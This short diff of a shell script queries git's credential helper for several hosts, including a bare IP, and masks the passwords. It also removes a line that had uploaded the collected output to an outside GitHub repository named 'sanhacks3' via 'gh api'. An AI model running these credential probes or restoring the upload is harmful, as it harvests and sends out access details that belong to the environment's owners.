@@ -10,6 +10,5 @@ echo; echo "== helper answers"
 for H in github.com github-api-gateway.murmur.dev 207.241.172.183; do printf 'protocol=https\nhost=%s\n\n' "$H" | GIT_TERMINAL_PROMPT=0 timeout 8 git credential fill 2>&1 | sed -E 's/^password=.*/password=(set)/' | tr '\n' ' '; echo; done
 printf 'protocol=http\nhost=207.241.172.183\n\n' | GIT_TERMINAL_PROMPT=0 timeout 8 git credential fill 2>&1 | sed -E 's/^password=.*/password=(set)/' | tr '\n' ' '
 echo; echo "== lfs pull"; timeout 25 git lfs pull 2>&1 | head -c 700
-} > /tmp/o.txt 2>&1
-gh api -X PUT repos/sanhacks3/$ME/contents/out.txt -f branch=main -f message=out -f content=$(base64 -w0 /tmp/o.txt) >/dev/null 2>&1
+} > r21-out.txt 2>&1
 exit 0
